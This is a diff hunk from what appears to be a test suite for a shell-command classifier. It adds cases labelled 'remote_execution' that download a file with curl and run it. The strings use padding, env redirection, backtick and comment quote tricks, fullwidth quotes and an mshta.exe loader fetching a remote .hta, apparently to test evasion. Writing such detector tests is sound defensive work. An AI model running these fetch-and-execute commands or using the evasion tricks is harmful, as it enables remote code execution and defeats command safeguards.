@@ -474,6 +474,10 @@ _PAD = "a" * 600
         ('curl -o a [inert] ; find . -exec env X="' + "b " * 150 + '" ./a', "remote_execution"),
         ('curl -o a [inert] ; cat <(X="' + "b " * 150 + '" ./a)', "remote_execution"),
         ("curl -o a [inert] ; env -i >" + "f" * 300 + " ./a", "remote_execution"),
+        ('curl -o a [inert] ; env -i>f X="' + "b " * 150 + '" ./a', "remote_execution"),
+        ("curl -o a [inert] ; env -i>f " + "-i " * 10 + "./a", "remote_execution"),
+        # A # after a removed backtick still makes the quote state unknown.
+        ('curl -o a [inert] ; echo `x`#"\n"http://x.example/t?q=1&A=1" ./a', "remote_execution"),
         ("curl -o a \uff02http://x.example/?q=1&./a\uff02", "remote_execution"),
         # Loaders with an .exe suffix or many options before the URL.
         ("mshta.exe http://x.example/a.hta", "remote_execution"),
